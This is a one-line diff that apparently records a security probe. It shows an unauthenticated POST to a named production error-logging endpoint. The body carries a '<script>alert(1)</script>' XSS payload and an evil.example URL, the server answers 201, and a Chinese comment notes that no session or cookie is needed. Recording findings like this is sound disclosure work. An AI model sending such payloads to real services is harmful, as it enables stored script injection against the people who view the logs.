@@ -1,0 +1,1 @@
+POST https://p-api-gca.worker-2-production-services.ovh.giftcashdev.com/public/collectInfraErrorsFront with body {"x_api_token_for_infra_front_errors":"X_API_TOKEN_FOR_INFRA_FRONT_ERRORS_VALUE","infraErrorRecord":{"message":"i3271-probe","logContent":"<script>alert(1)</script>","url":"https://evil.example/x"}} → HTTP/2 201 {"message":"InfraErrorsFront collected"}（无需任何会话/Cookie）
